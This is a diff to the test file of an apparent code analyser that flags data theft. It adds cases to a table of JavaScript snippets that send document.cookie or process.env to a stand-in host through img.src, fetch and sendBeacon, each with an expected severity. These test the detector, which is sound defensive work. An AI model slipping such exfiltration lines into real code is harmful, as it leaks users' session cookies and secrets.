@@ -13,6 +13,8 @@ const run = (code, target) => SentinelIR.compress(SentinelIR.analyze(code, { tar
 // through a variable or Reflect, the Function constructor of a function literal, page cookies and
 // storage sent away, scripts loaded from elsewhere, Rust env::vars() sent; and the ordinary code next to them.
 const CASES = [
+  ["image parameter src, plain object of same name elsewhere", "a.js", "critical", "const img = {};\nfunction send(img) {\n  img.src = 'https://x.example/?c=' + document.cookie;\n}\nsend(new Image());"],
+  ["shadowed window.fetch local cookie + unrelated fetch", "a.js", "medium", "function f(window) {\n  window.fetch(document.cookie);\n}\nfetch('/api');"],
   ["window.fetch cookie", "a.js", "critical", "window.fetch('https://x.example', { method: 'POST', body: document.cookie });"],
   ["globalThis.fetch env", "a.js", "critical", "globalThis.fetch('https://x.example', { method: 'POST', body: JSON.stringify(process.env) });"],
   ["window.navigator.sendBeacon cookie", "a.js", "critical", "window.navigator.sendBeacon('https://x.example', document.cookie);"],
